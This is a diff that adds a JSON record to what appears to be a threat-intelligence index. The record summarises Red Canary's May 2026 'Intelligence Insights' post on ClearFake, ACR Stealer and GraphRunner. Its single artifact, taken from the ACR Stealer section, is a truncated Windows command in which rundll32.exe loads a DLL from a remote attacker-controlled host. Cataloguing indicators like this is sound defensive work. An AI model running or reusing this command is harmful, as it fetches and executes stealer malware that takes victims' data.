@@ -1,0 +1,22 @@
+{
+ "id": "2026-05-26-red-canary-intelligence-insights-may-2026",
+ "source": "red-canary",
+ "sourceName": "Red Canary",
+ "title": "Intelligence Insights: May 2026",
+ "url": "https://redcanary.com/blog/threat-intelligence/intelligence-insights-may-2026/",
+ "published": "2026-05-26",
+ "summary": "ClearFake is in command and ACR Stealer and GraphRunner debut in this month’s edition of Intelligence Insights",
+ "techniques": [],
+ "cves": [],
+ "queries": [],
+ "artifacts": [
+  {
+   "kind": "command",
+   "platform": "windows",
+   "raw": "'C:\\Windows\\system32\\rundll32.exe' \\\\sphere-api.dialectosphere.in.net\\05fe317c-0981-4de2-bc8a-930d369db441\\ck-3d80df5d12cdfe6450a782fc87bf66b444.google,#1\"",
+   "program": "rundll32.exe",
+   "truncated": true,
+   "section": "All about ACR Stealer"
+  }
+ ]
+}
